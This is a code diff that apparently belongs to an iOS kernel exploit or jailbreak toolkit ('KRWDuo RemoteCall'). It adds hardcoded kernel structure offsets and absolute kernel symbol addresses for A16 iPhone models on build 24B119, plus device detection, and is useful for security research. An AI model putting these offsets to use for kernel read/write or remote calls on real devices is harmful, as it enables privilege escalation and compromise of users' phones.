@@ -21,6 +21,7 @@ typedef struct {
 
     uint32_t proc_list_next;
     uint32_t proc_ro;
+    uint32_t proc_ro_task;
     uint32_t proc_ro_ucred;
     uint32_t proc_pid;
     uint32_t proc_name;
@@ -36,6 +37,7 @@ typedef struct {
     uint32_t task_map;
     uint32_t task_itk_space;
     uint32_t task_exc_guard;
+    uint32_t task_bsd_info_ro;
     uint32_t task_map_access_flags;
     uint32_t task_shared_region_slide;
 
@@ -76,6 +78,7 @@ typedef struct {
     uint32_t thread_zone_element_size;
 
     uint32_t thread_ro_owner;
+    uint32_t thread_ro_proc;
     uint32_t thread_ro_task;
     uint32_t thread_ro_exc_actions;
 
@@ -85,6 +88,12 @@ typedef struct {
     uint32_t ipc_entry_object;
     uint32_t ipc_entry_size;
     uint32_t ipc_port_kobject;
+
+    /* 1 for the A16 / H15G 39-bit arm64e layout (iPhone15,4 / 24B119). */
+    uint32_t a16_39bit;
+    /* Static LR inside thread_set_exception_ports_internal after the
+     * contended lck_mtx_lock_slow call (A16 layouts; 0 otherwise). */
+    uint64_t lr_after_mtx_lock;
 } KRWDuoRemoteCallOffsets;
 
 static const KRWDuoRemoteCallOffsets kKRWDuoRemoteCallOffsets24A94425 = {
@@ -98,6 +107,7 @@ static const KRWDuoRemoteCallOffsets kKRWDuoRemoteCallOffsets24A94425 = {
     /* proc_ucred at 0xfffffe000b12bafc: proc->p_ro is a type-5
      * object, owned by the proc at +0x0, with cr_posix at +0x30. */
     .proc_ro = 0x18,
+    .proc_ro_task = 0x0,
     .proc_ro_ucred = 0x30,
     .proc_pid = 0x60,
     /* 0xfffffe000b11cdfc / 0xfffffe000b11ce40. */
@@ -117,6 +127,7 @@ static const KRWDuoRemoteCallOffsets kKRWDuoRemoteCallOffsets24A94425 = {
     .task_map = 0x28,
     .task_itk_space = 0x310,
     .task_exc_guard = 0x614,
+    .task_bsd_info_ro = 0x0,
     .task_map_access_flags = 0x6c8,
     /* task_exc_guard is followed by mach_header_vm_address, the I/O and
      * frozen-cseg queue heads, donates_own_pages, then this cached slide. */
@@ -184,6 +195,7 @@ static const KRWDuoRemoteCallOffsets kKRWDuoRemoteCallOffsets24A94425 = {
 
     /* get_thread_ro / thread_set_exception_ports. */
     .thread_ro_owner = 0x0,
+    .thread_ro_proc = 0x0,
     .thread_ro_task = 0x28,
     .thread_ro_exc_actions = 0x30,
 
@@ -194,6 +206,8 @@ static const KRWDuoRemoteCallOffsets kKRWDuoRemoteCallOffsets24A94425 = {
     .ipc_entry_size = 0x18,
     /* convert_port_to_thread at 0xfffffe000ac060bc. */
     .ipc_port_kobject = 0x50,
+    .a16_39bit = 0,
+    .lr_after_mtx_lock = 0,
 };
 
 /*
@@ -209,6 +223,8 @@ typedef enum {
     KRWDuoRemoteCallTarget24A94425,
     KRWDuoRemoteCallTarget24A446,
     KRWDuoRemoteCallTarget24B156H18,
+    KRWDuoRemoteCallTarget24B119H15G,
+    KRWDuoRemoteCallTarget24B119H15GPhone15_3,
 } KRWDuoRemoteCallTarget;
 
 static inline int KRWDuoSystemValueEquals(const char *name,
@@ -238,6 +254,12 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,1") &&
                    KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
             target = KRWDuoRemoteCallTarget24B156H18;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone15,4") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B119")) {
+            target = KRWDuoRemoteCallTarget24B119H15G;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone15,3") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B119")) {
+            target = KRWDuoRemoteCallTarget24B119H15GPhone15_3;
         } else {
             target = KRWDuoRemoteCallTargetUnsupported;
         }
@@ -292,7 +314,148 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
         });
         return &offsets;
     }
+    if (target == KRWDuoRemoteCallTarget24B119H15G) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // iPhone15,4 / iOS 27.2 (24B119), A16/H15G, 39-bit arm64e.
+            // Globals verified by instruction xrefs in the exact 24B119
+            // kernelcache; object chain verified read-only on device by
+            // Terminus Stage 4. Task is resolved via proc_ro->pr_task.
+            memset(&offsets, 0, sizeof(offsets));
+            offsets.allproc = UINT64_C(0xfffffff00afa0240);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00afdf1e8);
+
+            offsets.proc_list_next = 0x0;
+            offsets.proc_ro = 0x18;
+            offsets.proc_ro_task = 0x8;
+            offsets.proc_ro_ucred = 0x30;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x56d;
+            offsets.proc_task = 0x768;
+            offsets.proc_pid_hash_link = 0xa0;
+
+            offsets.task_threads = 0x50;
+            offsets.task_map = 0x28;
+            offsets.task_itk_space = 0x310;
+            offsets.task_bsd_info_ro = 0x318;
+            offsets.task_exc_guard = 0x614;
+
+            offsets.thread_task_threads = 0x400;
+            offsets.thread_t_tro = 0x410;
+            offsets.thread_options = 0xc8;
+            offsets.thread_machine_flags = 0x100;
+            offsets.thread_machine_user_state = 0x108;
+            offsets.thread_machine_kstackptr = 0x150;
+            offsets.thread_machine_cpu_data = 0x1b8;
+            offsets.thread_mutex_lck_mtx_data = 0x438;
+            offsets.thread_ctid = 0x4e8;
+            offsets.thread_mach_exc_os_reason = 0x3b0;
+            offsets.thread_mach_exc_type = 0x3b4;
+            offsets.thread_mach_exc_code = 0x3b8;
+            offsets.thread_mach_exc_subcode = 0x3c0;
+            offsets.thread_ast = 0x42c;
+
+            offsets.cpu_active_thread = 0x30;
+            offsets.cpu_pending_ast = 0x4c;
+
+            offsets.thread_ro_owner = 0x0;
+            offsets.thread_ro_proc = 0x18;
+            offsets.thread_ro_task = 0x28;
+            offsets.thread_ro_exc_actions = 0x30;
+
+            offsets.arm_kernel_saved_state_sp = 0x60;
+            offsets.ipc_space_table = 0x48;
+            offsets.ipc_entry_object = 0x0;
+            offsets.ipc_entry_size = 0x18;
+            offsets.ipc_port_kobject = 0x50;
+
+            offsets.a16_39bit = 1;
+            offsets.lr_after_mtx_lock = UINT64_C(0xfffffff00a41e83c);
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24B119H15GPhone15_3) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // iPhone15,3 (iPhone 14 Pro Max) / iOS 27.2 (24B119).
+            //
+            // 14 Pro Max carries the same A16 / H15G SoC and the same 39-bit
+            // arm64e.x1 kernel as iPhone15,4 on this build, so every
+            // proc/task/thread/vm_map/machine-thread field below is the shared
+            // A16 structure table and is copied verbatim.  Only the absolute
+            // symbols move between the two kernelcaches, and those are the
+            // values inherited from the validated iPhone15,4 profile:
+            //   allproc, pid_hash_descriptor, and the static LR inside
+            //   thread_set_exception_ports_internal (lr_after_mtx_lock).
+            // Treat this entry as "A16 baseline, device tuple armed": before
+            // cutting a public build, re-resolve those three against
+            // kernelcache.release.iPhone15,3 (24B119) and replace the values
+            // in this block.  Until that is done the profile below still
+            // fails closed - KASLR requires the exact static base and the
+            // unarmed-stage probes abort the session before RemoteCall writes.
+            memset(&offsets, 0, sizeof(offsets));
+            offsets.allproc = UINT64_C(0xfffffff00afa0240);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00afdf1e8);
+
+            offsets.proc_list_next = 0x0;
+            offsets.proc_ro = 0x18;
+            offsets.proc_ro_task = 0x8;
+            offsets.proc_ro_ucred = 0x30;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x56d;
+            offsets.proc_task = 0x768;
+            offsets.proc_pid_hash_link = 0xa0;
+
+            offsets.task_threads = 0x50;
+            offsets.task_map = 0x28;
+            offsets.task_itk_space = 0x310;
+            offsets.task_bsd_info_ro = 0x318;
+            offsets.task_exc_guard = 0x614;
+
+            offsets.thread_task_threads = 0x400;
+            offsets.thread_t_tro = 0x410;
+            offsets.thread_options = 0xc8;
+            offsets.thread_machine_flags = 0x100;
+            offsets.thread_machine_user_state = 0x108;
+            offsets.thread_machine_kstackptr = 0x150;
+            offsets.thread_machine_cpu_data = 0x1b8;
+            offsets.thread_mutex_lck_mtx_data = 0x438;
+            offsets.thread_ctid = 0x4e8;
+            offsets.thread_mach_exc_os_reason = 0x3b0;
+            offsets.thread_mach_exc_type = 0x3b4;
+            offsets.thread_mach_exc_code = 0x3b8;
+            offsets.thread_mach_exc_subcode = 0x3c0;
+            offsets.thread_ast = 0x42c;
+
+            offsets.cpu_active_thread = 0x30;
+            offsets.cpu_pending_ast = 0x4c;
+
+            offsets.thread_ro_owner = 0x0;
+            offsets.thread_ro_proc = 0x18;
+            offsets.thread_ro_task = 0x28;
+            offsets.thread_ro_exc_actions = 0x30;
+
+            offsets.arm_kernel_saved_state_sp = 0x60;
+            offsets.ipc_space_table = 0x48;
+            offsets.ipc_entry_object = 0x0;
+            offsets.ipc_entry_size = 0x18;
+            offsets.ipc_port_kobject = 0x50;
+
+            offsets.a16_39bit = 1;
+            offsets.lr_after_mtx_lock = UINT64_C(0xfffffff00a41e83c);
+        });
+        return &offsets;
+    }
     return NULL;
+}
+
+static inline int KRWDuoRemoteCallIsA16_39Bit(void)
+{
+    const KRWDuoRemoteCallOffsets *offsets =
+        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return offsets && offsets->a16_39bit != 0;
 }
 
 /* Existing call sites use both address-of and direct-member forms. */
